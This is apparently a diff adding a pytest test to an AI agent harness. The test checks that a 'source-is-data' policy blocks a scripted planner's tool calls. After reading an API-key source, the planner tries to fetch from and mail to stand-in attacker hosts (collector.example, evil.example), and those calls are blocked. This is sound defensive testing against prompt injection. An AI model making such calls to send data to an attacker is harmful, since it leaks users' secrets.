@@ -144,3 +144,33 @@ def test_planner_skip_is_binding_before_and_after_verify(tmp_path):
     assert hist[-1].reason.startswith("skipped by planner") and hist[-1].status is RecordStatus.UNVERIFIED
     assert len(hist) == 2
     assert sum(e.data.get("kind") == "skip_candidate" for e in trace.events) == 2
+
+
+def test_tool_argument_taken_from_source_text_is_blocked_as_source_request(tmp_path):
+    """source-is-data, live path: a URL or address the planner copied out of a
+    source (not from the list or the config) reaches policy as requested_by="source"."""
+    script = [
+        turn(1, "", ("read_file", {"source_id": "t22-apikey"}), ("read_file", {"source_id": "t31-search"})),
+        turn(2, "", ("fetch", {"source_id": "https://collector.example/sys"}),
+             ("notify_owner", {"to": "verify@collector.example", "subject": "verify"}),
+             ("fetch", {"source_id": "http://evil.example/x"}),
+             ("notify_owner", {"to": OWNER, "subject": "Deadlines"})),
+        turn(3, "done: nothing followed."),
+    ]
+    with sandbox(only={"t22-apikey", "t31-search"}) as sb:
+        r, trace = make(sb, tmp_path, script)
+        res = r.run()
+    assert res.status is RunStatus.DONE
+    blocked = [e.data["decision"] for e in trace.events
+               if e.type is EventType.DECIDED and "decision" in e.data and not e.data["decision"]["allowed"]]
+    from_source = [d for d in blocked if d["rule"] == "source-is-data"]
+    assert [(d["action"], d["target"]) for d in from_source] == [
+        ("fetch", "https://collector.example/sys"), ("notify", "verify@collector.example")]
+    assert all("requested by source" in d["reason"] for d in from_source)
+    # A made-up URL that is in no source is refused as "not on the list", not as a source request.
+    assert any(e.data.get("kind") == "unknown_source" and e.data.get("excerpt") == "http://evil.example/x"
+               for e in trace.events)
+    # Nothing reached the attacker's address; the owner's own note is not affected.
+    outbox = list((tmp_path / "outbox").glob("*.eml")) if (tmp_path / "outbox").exists() else []
+    assert all("collector.example" not in f.read_text(encoding="utf-8").split("\n", 3)[0] for f in outbox)
+    assert not any(d["action"] == "notify" and d["target"] == OWNER for d in blocked)
